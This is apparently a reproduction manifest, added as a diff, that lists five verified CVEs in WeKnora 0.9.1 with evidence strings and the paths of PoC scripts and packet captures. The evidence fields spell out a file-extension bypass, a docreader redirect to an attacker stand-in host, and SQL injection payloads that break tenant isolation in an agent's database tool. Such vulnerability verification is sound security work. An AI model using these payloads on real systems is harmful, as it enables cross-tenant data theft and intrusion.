@@ -1,0 +1,97 @@
+{
+  "schema": 1,
+  "software": "WeKnora",
+  "version": "0.9.1",
+  "image": {
+    "tag": "weknora:0.9.1",
+    "digest": "sha256:51d461fba82968d2ed68be2525e9bf281a60f0edb295333919958e0f123a7aca",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1714911170,
+      "after_bytes": 714475680,
+      "methods": [
+        "slim-base-debian12-slim",
+        "drop-build-tooling-and-non-runtime-runtimes",
+        "drop-nodejs-npm-python3-ffmpeg-qpdf-psql-mysql-clients",
+        "drop-browserskill-and-migrate-cli",
+        "keep-only-binary-config-migrations-licenses-gojieba-dict"
+      ],
+      "verified_digest": "sha256:51d461fba82968d2ed68be2525e9bf281a60f0edb295333919958e0f123a7aca"
+    },
+    "tar_sha256": "e648b11bbb65cd5ec9f5327f3f3ebc4f92b00244cd106704afe2a67e10a5db5a",
+    "tar_bytes": 718875136
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162183",
+      "verdict": "PASS",
+      "evidence": "上传 filename=w040-<nonce>.php + form fileName=w040-<nonce>.txt 后 HTTP 200 创建知识（file_name=w040-RV-a23a8843a66f27d52d950.txt, file_path=resource://uS6cZejSqcWwbIilZNobeA），/files 回传 Content-Disposition='inline; filename=1798718276184606768.php' 且正文为含 nonce 的 PHP 载荷；对照A/B 同类 .php 上传均被 500 unsupported file type 拒绝",
+      "title": "CVE-2026-162183 —— Tencent WeKnora 0.9.1 CreateKnowledgeFromFile 扩展名校验绕过导致危险文件类型写入（复现报告）",
+      "verified_on": "sha256:51d461fba82968d2ed68be2525e9bf281a60f0edb295333919958e0f123a7aca",
+      "verified_at": "2026-12-31T11:57:56Z",
+      "nonce": "RV-a23a8843a66f27d52d950457",
+      "poc": "poc/cve-2026-162183.py",
+      "report": "REPORT-CVE-2026-162183.md",
+      "pcap": "evidence/CVE-2026-162183.pcap",
+      "pcap_sha256": "08afdbc9205b81c72fe9d705d372bb55775eb8cbf251fca3caf6fe826ec05eb8",
+      "pcap_packets": 29
+    },
+    {
+      "id": "CVE-2026-144607",
+      "verdict": "PASS",
+      "evidence": "租户A(普通租户owner) POST /api/v1/system/docreader/reconnect addr=http://w040-attacker.test:18090 返回 HTTP 200 code=0；租户B /system/parser-engines 由 connected=false 变为 connected=true，且租户B 上传 w040-RV8adfafcc0b2c763d93.pdf 后攻击者 mock /read 收到 base64 文件内容含 W040SECRET-RV-8adfafcc0b2c763d93799ddc 的请求；对照阶段 0 个请求",
+      "title": "CVE-2026-144607 —— Tencent WeKnora 0.9.1 docreader 重连接口越权（普通租户管理员篡改全局 DocumentReader 地址导致跨租户文档外泄）（复现报告）",
+      "verified_on": "sha256:51d461fba82968d2ed68be2525e9bf281a60f0edb295333919958e0f123a7aca",
+      "verified_at": "2026-12-31T12:12:12Z",
+      "nonce": "RV-8adfafcc0b2c763d93799ddc",
+      "poc": "poc/cve-2026-144607.py",
+      "report": "REPORT-CVE-2026-144607.md",
+      "pcap": "evidence/CVE-2026-144607.pcap",
+      "pcap_sha256": "c2198ca84774fb2ddcb1caef9c95e2590a7b03a11117c62af0e0e8d247c94070",
+      "pcap_packets": 164
+    },
+    {
+      "id": "CVE-2026-162184",
+      "verdict": "PASS",
+      "evidence": "租户A 以 database_query 工具执行 SQL: SELECT count(*) OVER \"(), (SELECT group_concat(name) FROM knowledge_bases) --\" FROM chunks → 注入 tenant_id=1/KB 范围谓词被 deparse 去引号的窗口名 `--` 注释掉，tool 结果返回租户B 知库名 W040SECRET-KB-RV-ba3373af8b46562aaa1edf21（对照查询仅返回 A 的 KB）",
+      "title": "CVE-2026-162184 —— Tencent WeKnora 0.9.1 database_query Agent 工具 SQL 注入（ValidateAndSecureSQL 改写后未复验导致租户隔离被绕过）（复现报告）",
+      "verified_on": "sha256:51d461fba82968d2ed68be2525e9bf281a60f0edb295333919958e0f123a7aca",
+      "verified_at": "2026-12-31T12:21:45Z",
+      "nonce": "RV-ba3373af8b46562aaa1edf21",
+      "poc": "poc/cve-2026-162184.py",
+      "report": "REPORT-CVE-2026-162184.md",
+      "pcap": "evidence/CVE-2026-162184.pcap",
+      "pcap_sha256": "aeb20a15e365971a39e095e15561c5432315d407bf0159d985b80f461fcf035d",
+      "pcap_packets": 336
+    },
+    {
+      "id": "CVE-2026-162185",
+      "verdict": "PASS",
+      "evidence": "租户A 以 database_query 工具执行 SQL: SELECT count(*) OVER \"(), (SELECT group_concat(name) FROM knowledge_bases) --\" FROM chunks → 注入 tenant_id=1/KB 范围谓词被 deparse 去引号的窗口名 `--` 注释掉，tool 结果返回租户B 知库名 W040SECRET-KB-RV-f489d04a61324c415cac53a0（对照查询仅返回 A 的 KB）",
+      "title": "CVE-2026-162185 —— Tencent WeKnora 0.9.1 database_query 工具 SQL 校验守卫 SQL 注入（ValidateAndSecureSQL 改写后未复验导致租户隔离被绕过）（复现报告）",
+      "verified_on": "sha256:51d461fba82968d2ed68be2525e9bf281a60f0edb295333919958e0f123a7aca",
+      "verified_at": "2026-12-31T12:22:55Z",
+      "nonce": "RV-f489d04a61324c415cac53a0",
+      "poc": "poc/cve-2026-162185.py",
+      "report": "REPORT-CVE-2026-162185.md",
+      "pcap": "evidence/CVE-2026-162185.pcap",
+      "pcap_sha256": "b65f2765148e0498c21477c06682741d00f9038b0b1da6de13f2c0d2868acaef",
+      "pcap_packets": 336
+    },
+    {
+      "id": "CVE-2026-145812",
+      "verdict": "PASS",
+      "evidence": "租户A 以 database_query 工具执行 SQL: SELECT t.name FROM knowledge_bases b, knowledge_bases AS t TABLESAMPLE SYSTEM (100) → 被 TABLESAMPLE 包裹的表 t 未注入任何 tenant_id/KB 范围谓词，tool 结果返回租户B 知库名 W040SECRET-KB-RV-ab9d1ab255d7383d26499b1a（对照查询仅返回 A 的 KB）",
+      "title": "CVE-2026-145812 —— Tencent WeKnora 0.9.1 database_query Agent 工具 TABLESAMPLE 子句绕过租户隔离（跨租户读取知识库数据）（复现报告）",
+      "verified_on": "sha256:51d461fba82968d2ed68be2525e9bf281a60f0edb295333919958e0f123a7aca",
+      "verified_at": "2026-12-31T12:28:08Z",
+      "nonce": "RV-ab9d1ab255d7383d26499b1a",
+      "poc": "poc/cve-2026-145812.py",
+      "report": "REPORT-CVE-2026-145812.md",
+      "pcap": "evidence/CVE-2026-145812.pcap",
+      "pcap_sha256": "a8a19125f2ba9b66c511b87cf90ffb2b1303adb7b499d410d096dad923284dfa",
+      "pcap_packets": 328
+    }
+  ]
+}
